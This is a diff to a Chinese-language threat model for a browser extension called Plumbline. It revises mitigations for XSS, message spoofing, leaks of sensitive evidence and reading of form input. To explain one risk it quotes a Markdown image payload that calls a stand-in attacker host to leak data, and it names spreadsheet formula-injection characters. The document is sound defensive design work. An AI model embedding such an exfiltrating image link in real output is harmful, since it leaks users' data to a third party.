@@ -1,6 +1,6 @@
 # Plumbline 威脅模型
 
-> 版本:階段 0 草案(2026-12-06)。每個階段結束時更新。API 依據見 [chrome-api-notes.md](./chrome-api-notes.md)。
+> 版本:階段 0(2026-12-06 核准並修訂)。每個階段結束時更新。API 依據見 [chrome-api-notes.md](./chrome-api-notes.md)。
 
 ## 1. 範圍與假設
 
@@ -56,7 +56,7 @@
 
 | ID | 威脅 | 嚴重度 | 對策 | 里程碑 |
 |---|---|---|---|---|
-| R1 | 網頁在 inline script、屬性、URL、cookie 名稱中放入 HTML/JS,經 evidence 流進 report 頁造成 XSS,進而取得擴充權限 | 高 | UI 一律用 `textContent` / `createElement` 渲染,禁止 `innerHTML`、`insertAdjacentHTML`、`document.write`;ESLint 加 `no-unsanitized` 類規則;擴充頁面 CSP `script-src 'self'; object-src 'none'; base-uri 'none'`,評估加入 `require-trusted-types-for 'script'`;惡意 fixture 測試 | M1(CSP、lint)、M3(渲染) |
+| R1 | 網頁在 inline script、屬性、URL、cookie 名稱中放入 HTML/JS,經 evidence 流進 report 頁造成 XSS,進而取得擴充權限 | 高 | UI 一律用 `textContent` / `createElement` 渲染,禁止 `innerHTML`、`insertAdjacentHTML`、`document.write`;ESLint 加 `no-unsanitized` 類規則;擴充頁面 CSP `script-src 'self'; object-src 'none'; base-uri 'none'`,`frame-ancestors`、`require-trusted-types-for 'script'`、`default-src 'self'` 於 M1 實測後決定是否寫入(chrome-api-notes V8);惡意 fixture 測試 | M1(CSP、lint)、M3(渲染) |
 | R2 | 超長字串、深層巢狀、大量節點造成 report 頁或 SW 當機(DoS) | 中 | evidence 單筆長度上限(例如 2 KB,截斷並標註)、每頁 Finding 數上限、掃描節點數上限與時間預算 | M2 |
 | R3 | 匯出 Markdown 被注入:evidence 含 `![](https://attacker/?leak=...)`,在 Markdown 檢視器中自動載入圖片外洩資料;或連結偽裝 | 高 | Markdown 匯出時所有不受信任字串放入程式碼區塊或跳脫 `` ` `` `[` `]` `(` `)` `!` `<` `>` 等字元;不輸出可自動載入的圖片語法;URL 以純文字呈現 | M3 |
 | R4 | JSON 匯出被下游工具誤用(例如貼進試算表觸發公式) | 低 | JSON 由 `JSON.stringify` 產生;不提供 CSV;若日後加入 CSV,前綴 `'` 處理 `= + - @` | M3 |
@@ -67,10 +67,10 @@
 | ID | 威脅 | 嚴重度 | 對策 | 里程碑 |
 |---|---|---|---|---|
 | C1 | 網頁(或注入同頁的其他擴充)竄改 DOM、原型、全域 API,讓 content script 取得錯誤資料或逃避偵測 | 中 | 預設只用 ISOLATED world(頁面無法改寫隔離世界的 JS 原型,但可改 DOM);報告註明「頁面可影響掃描結果」;重要判斷盡量交叉比對 webRequest 資料 | M2 |
-| C2 | 網頁偵測到掃描後切換為無害內容(cloaking) | 中 | 不注入 `web_accessible_resources`(官方指出會讓擴充可被偵測);報告不宣稱「無發現即安全」 | M1、M3 |
+| C2 | 網頁偵測到掃描後切換為無害內容(cloaking) | 中 | 不注入 `web_accessible_resources`(官方指出會讓擴充可被偵測);報告不宣稱「無發現即安全」;不採用 MAIN world hook(已定案) | M1、M3 |
 | C3 | 網頁偽造 `window.postMessage` 冒充 content script | 中 | 不以 postMessage 作為資料通道;content script ↔ SW 只用 `chrome.runtime` 訊息 | M2 |
 | C4 | 被入侵或被操弄的 content script 傳送惡意訊息給 SW(官方建議假設 content script 訊息可能被偽造) | 高 | SW 驗證 `sender.id === chrome.runtime.id`、`sender.tab`/`sender.frameId` 與掃描任務一致;所有訊息用 schema 驗證(型別、長度、列舉值);content script 無法觸發權限請求、匯出或設定變更 | M2 |
-| C5 | 其他擴充送訊息給 Plumbline | 中 | 不註冊 `onMessageExternal` / `onConnectExternal`;manifest 設 `externally_connectable: { "ids": [], "matches": [] }` 明確封閉(**[待驗證]** 空陣列行為,M1 實測) | M1 |
+| C5 | 其他擴充送訊息給 Plumbline | 中 | 不註冊 `onMessageExternal` / `onConnectExternal`;manifest 設 `externally_connectable: { "ids": [], "matches": [] }` 明確封閉(**[待驗證]** chrome-api-notes V9) | M1 |
 | C6 | 送往 content script 的資料外洩給網頁 | 中 | content script 不接收規則以外的敏感資料;不把其他分頁、cookie、擴充清單傳給 content script | M2 |
 
 ### 4.3 規則被竄改或惡意規則(T3、T5)
@@ -97,10 +97,30 @@
 | ID | 威脅 | 嚴重度 | 對策 | 里程碑 |
 |---|---|---|---|---|
 | D1 | 擴充本身外送資料(遙測、錯誤回報、字型、CDN) | 高 | 禁止任何網路請求;CSP `connect-src 'self'`、`default-src 'self'`;所有資源打包;CI 掃描產物中的 `http(s)://` 字串並與白名單比對 | M1 |
-| D2 | 報告含 cookie 值、session token,使用者分享報告時外洩 | 高 | 預設遮罩 cookie 值與 URL 中疑似識別碼的參數值(只保留長度與前 4 字元);匯出前提示;提供「包含原始值」選項需使用者勾選 | M3 |
+| D2 | evidence 含敏感資料(cookie 值、session token、URL 參數中的識別碼、inline script 內的疑似金鑰與 token、電子郵件與電話等個資),使用者分享報告時外洩 | 高 | **所有 evidence 都必須經過遮罩才能離開收集端**,規則見 4.5.1;匯出前提示;報告不提供「顯示原始值」的功能 | M2(遮罩器)、M3(渲染與匯出) |
+| D6 | 掃描讀到使用者正在輸入的內容(密碼、信用卡、訊息草稿) | 高 | **不讀取任何表單欄位的值**,規則見 4.5.2;ESLint 禁止在 `src/content/` 存取 `.value`、`.checked`、`.selectedOptions`、`.files`、`FormData`;fixture 測試確認已填寫的欄位值不出現在 Finding 中 | M1(lint)、M2 |
 | D3 | `chrome.storage.local` 累積瀏覽紀錄 | 中 | 觀察資料存 `storage.session`(關閉瀏覽器即清除);local 只存設定;報告只在使用者按「儲存」時保留,並可一鍵清除 | M2 |
 | D4 | 無痕視窗資料混入一般儲存 | 中 | 不在 manifest 設定 `incognito` 鍵(沿用預設);擴充預設不在無痕模式執行,需使用者在擴充詳細資料頁手動允許;若允許,無痕分頁的掃描資料只留在記憶體與 `storage.session`,不寫入 local(**[待驗證]** 無痕下 storage.session 的隔離行為) | M4 |
 | D5 | 擴充清單本身外洩(可作為使用者指紋) | 中 | 擴充稽核結果只在 report 頁顯示與匯出,不傳給 content script | M5 |
+
+#### 4.5.1 evidence 遮罩規則(D2)
+
+1. 遮罩在**收集端**(content script 與 SW 的觀察模組)完成,未遮罩的原始值不寫入 storage、不進入訊息、不進入報告模型。
+2. 適用於所有 evidence 來源,沒有例外:cookie 值、URL 查詢參數與 fragment、請求與回應標頭值、inline script 與 inline handler 摘錄、HTML 屬性值、`data-*` 屬性。
+3. 一律遮罩的型態:
+   - cookie 值、`Authorization` / `Set-Cookie` 等標頭值:只保留長度。
+   - 疑似金鑰或 token(符合已知前綴格式、JWT 三段式結構、長度與熵超過門檻的 base64 / 十六進位字串):保留前 4 字元與長度,其餘以 `…` 取代。
+   - 疑似個資(電子郵件、電話、身分證字號或信用卡格式的數字串):保留型態標籤,例如 `[email]`、`[phone]`,不保留內容。
+   - URL:保留 scheme、主機、路徑;查詢參數保留名稱,值依上述規則處理。
+4. inline script 摘錄只取觸發規則的片段與前後有限字元,先遮罩再截斷。
+5. 遮罩器是單一共用模組,有獨立測試;新增 evidence 來源時必須經過它(型別上以「已遮罩字串」的品牌型別強制)。
+6. 遮罩是盡力而為的啟發式,無法保證辨識所有敏感資料;報告匯出前固定提示使用者自行檢查。
+
+#### 4.5.2 表單欄位(D6)
+
+- 不讀取:`input.value`、`textarea.value`、`select` 的選取值、`checked` 狀態、`files`、`contenteditable` 元素的文字內容、`FormData`。
+- 只讀取:欄位的 `type`、`name`、`autocomplete` 屬性、是否隱藏,以及表單的 `action` 目的地與 `method`。
+- HTML 原始碼中寫死的 `value="…"` 屬性(例如 hidden 欄位的預設值)視為不受信任的 evidence,同樣不收集其值,只記錄「存在預設值」與長度。
 
 ### 4.6 供應鏈(T3)
 
@@ -115,9 +135,24 @@
 
 | ID | 威脅 | 嚴重度 | 對策 | 里程碑 |
 |---|---|---|---|---|
-| F1 | 使用者把「沒有發現」理解成「安全」 | 高 | UI 與報告固定顯示「掃描範圍與限制」區塊(用了哪些權限、哪些看不到);不使用「安全」「無威脅」字樣 | M3 |
+| F1 | 使用者把「沒有發現」理解成「安全」 | 高 | UI 與報告固定顯示「掃描範圍與限制」區塊,內容見 4.7.1;不使用「安全」「無威脅」字樣 | M3 |
 | F2 | 推測性結論被當成事實 | 中 | Finding 必填 confidence;suspected / likely 一律在標題前加「疑似」;rules-guide 規定每條規則的信心等級依據 | M2、M3 |
-| F3 | activeTab 模式看不到第三方請求卻未告知 | 中 | 報告註明「本次以基本模式掃描,未觀察第三方網路請求」 | M3 |
+| F3 | 受限模式看不到完整網路請求卻未告知 | 中 | 報告的「掃描範圍與限制」標明本次分析模式與可能遺漏的部分(4.7.1) | M3 |
+
+#### 4.7.1 報告的「掃描範圍與限制」必備內容
+
+每份報告(畫面、Markdown、JSON 匯出)都包含:
+
+1. **本次分析模式**,二擇一:
+   - **受限模式**:只使用 DOM 與 Performance API(activeTab)。
+   - **完整觀察模式**:使用者已授權 webRequest 與主機權限。
+2. **本次使用的權限**與掃描時間、頁面 URL(已遮罩查詢參數)。
+3. **可能遺漏的部分**,依實際情況列出:
+   - Resource Timing 緩衝區達到上限時:上限筆數,以及「之後載入的資源未列入」。
+   - 未掃描的框架清單(跨網域 iframe、無法注入的框架),只列出其 `src` 主機。
+   - 受限模式下:看不到 HttpOnly cookie、回應標頭、失敗或被重新導向的請求。
+   - 規則因時間預算未完成的項目。
+4. 固定聲明:報告只描述掃描當下可觀察的證據,沒有發現不代表安全。
 
 ## 5. 殘餘風險
 
